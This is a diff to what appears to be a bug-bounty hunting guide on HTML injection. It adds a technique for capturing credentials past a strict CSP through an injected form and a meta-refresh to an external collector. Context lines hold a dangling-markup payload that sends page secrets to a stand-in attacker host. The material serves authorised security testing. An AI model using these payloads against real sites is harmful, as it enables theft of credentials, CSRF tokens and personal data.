@@ -2,7 +2,7 @@
 name: hunt-html-injection
 description: "Hunt HTML Injection — user-supplied input is rendered as raw HTML in the response without sanitisation, allowing an attacker to inject arbitrary HTML tags (but not necessarily JavaScript). Lower severity than XSS but enables phishing, UI manipulation, and credential harvesting via injected forms. Use when testing text-display surfaces (search results, profile fields, comments, error messages, feedback forms). For markup that executes JavaScript, escalate to hunt-xss."
 sources: hackerone_public, public_research
-report_count: 6
+report_count: 7
 ---
 
 ## What is HTML Injection
@@ -19,6 +19,8 @@ HTML Injection occurs when user input is inserted into a page's HTML without esc
 - Stepping stone to XSS (may be blocked by WAF on `<script>` but not `<img onerror>`)
 - **Dangling-markup exfiltration** — even with `<script>` and event handlers filtered, an *unterminated* tag can capture page content that follows it. Inject `<img src='//attacker.tld/log?html=` (no closing quote/`>`); the browser treats everything up to the next `'` as the URL, leaking any CSRF token, secret, or PII rendered after your injection point to your server. Works where full XSS is blocked but raw `<` is reflected.
 - **Email/notification-context injection** — a field reflected unescaped into a transactional email (signup confirmation, admin alert, support-chat transcript) renders injected `<a>`/`<img>`/dangling markup in the *recipient's* inbox — an audience the web UI can't reach, and often the only place HTML is rendered unfiltered. Inject into name/subject/comment, then read the raw email source. Disclosed class: <https://hackerone.com/reports/1935628>, <https://hackerone.com/reports/3556892>.
+
+- **CSP-surviving credential capture via `form-action`** — on a strict CSP that blocks all script, remember `form-action` is independent and does NOT fall back to `default-src`; a policy missing an explicit `form-action` restriction (or allowing `'self'`) still lets an injected `<form>` (no `action`, so it submits back to the same page) with credential fields through. A second, hidden field named after the vulnerable parameter carries a follow-up payload; on submit the page reflects that payload as a referrer-policy meta tag (full URL) plus a `<meta http-equiv="refresh">` to an external collector — meta-refresh is a navigation, not a CSP-governed request, so the submitted values leak via the `Referer` header. When auditing HTML-injection findings behind CSP, always check whether `form-action` is set before writing the finding off as low-severity. Source: <https://portswigger.net/research/blind-trust-stealing-credentials-through-csp> (PortSwigger Research, Nov 2026). Escalation path: `hunt-xss`, `hunt-cors` (weak `script-src` host allowlists / JSONP gadgets are the sibling bypass in the same article).
 
 ## Attack Surface
 
